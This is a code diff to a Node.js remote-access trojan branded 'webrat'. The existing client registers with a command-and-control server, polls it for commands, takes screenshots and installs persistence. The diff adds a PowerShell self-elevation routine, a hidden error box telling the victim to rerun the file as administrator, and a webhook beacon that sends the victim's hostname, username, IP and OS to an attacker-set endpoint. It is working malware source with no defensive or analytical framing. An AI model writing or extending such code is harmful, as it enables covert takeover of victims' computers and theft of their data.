@@ -3,13 +3,17 @@
 const os = require('node:os');
 const fs = require('node:fs');
 const path = require('node:path');
-const { exec } = require('node:child_process');
+const { exec, execSync } = require('node:child_process');
 
 const C2 = '__C2__'.replace(/\/+$/, '');
 const KEY = '__KEY__';
 const TAG = '__TAG__';
 const BUILD = '__BUILD__';
 const FEATURES = __FEATURES__;
+const USERINIT = __USERINIT__;
+const WEBHOOK = '__WEBHOOK__';
+const CONN = __CONN__;
+const NEWCONN = __NEWCONN__;
 const POLL = 1500;
 const MAX = 8 * 1024 * 1024;
 
@@ -63,6 +67,73 @@ async function shot() {
   } catch { return ''; }
 }
 
+// ---- права администратора ----
+
+function isAdmin() {
+  try { execSync('fltmc', { stdio: 'ignore', windowsHide: true }); return true; }
+  catch { return false; }
+}
+
+function msgBox(text) {
+  const t = text.replace(/'/g, "''");
+  exec(`powershell -NoProfile -WindowStyle Hidden -Command "Add-Type -AssemblyName System.Windows.Forms; [System.Windows.Forms.MessageBox]::Show('${t}','webrat','OK','Error')"`);
+}
+
+function elevate() {
+  const self = process.argv[1];
+  if (!self) return false;
+  try {
+    execSync(`powershell -NoProfile -Command "Start-Process -FilePath 'node' -ArgumentList '\\"${self}\\"','-elev' -Verb RunAs"`, { stdio: 'ignore', windowsHide: true });
+    return true;
+  } catch { return false; }
+}
+
+// ---- webhook ----
+
+function isFirstRun() {
+  const p = path.join(process.env.APPDATA || os.homedir(), 'webrat', 'seen');
+  if (fs.existsSync(p)) return false;
+  fs.mkdirSync(path.dirname(p), { recursive: true });
+  fs.writeFileSync(p, '1');
+  return true;
+}
+
+async function hook(kind, ip) {
+  if (!WEBHOOK) return;
+  const isNew = kind === 'new';
+  const body = {
+    username: 'webrat',
+    embeds: [{
+      title: isNew ? 'new connect' : 'connect',
+      color: isNew ? 0x4da3ff : 0x2ecc71,
+      fields: [
+        { name: 'host', value: os.hostname(), inline: true },
+        { name: 'user', value: os.userInfo().username, inline: true },
+        { name: 'ip', value: ip || '—', inline: true },
+        { name: 'os', value: `${os.type()} ${os.release()} ${os.arch()}`, inline: true },
+        { name: 'tag', value: TAG, inline: true },
+        { name: 'build', value: BUILD, inline: true }
+      ],
+      footer: { text: 'webrat panel' },
+      timestamp: new Date().toISOString()
+    }]
+  };
+  await fetch(WEBHOOK, {
+    method: 'POST',
+    headers: { 'content-type': 'application/json' },
+    body: JSON.stringify(body)
+  }).catch(() => {});
+}
+
+async function announce(ip) {
+  if (!WEBHOOK) return;
+  if (NEWCONN && isFirstRun()) {
+    await hook('new', ip);
+    await new Promise((r) => setTimeout(r, 900));
+  }
+  if (CONN) await hook('connect', ip);
+}
+
 function persist() {
   if (!FEATURES.includes('persistence')) return;
   try {
@@ -80,6 +151,14 @@ function persist() {
 }
 
 async function main() {
+  const elevated = process.argv.slice(2).includes('-elev');
+
+  if (USERINIT && !isAdmin()) {
+    if (!elevated && elevate()) { setTimeout(() => process.exit(0), 400); return; }
+    msgBox('клиент запущен без прав администратора.\n\nЗапустите файл с правами администратора.');
+    return;
+  }
+
   persist();
   const reg = await post('/api/agent/register', {
     host: os.hostname(),
@@ -90,6 +169,7 @@ async function main() {
   });
   if (!reg || !reg.id) { setTimeout(main, 5000); return; }
   ID = reg.id;
+  announce(reg.ip);
 
   for (;;) {
     const r = await post('/api/agent/poll', { id: ID, tag: TAG });
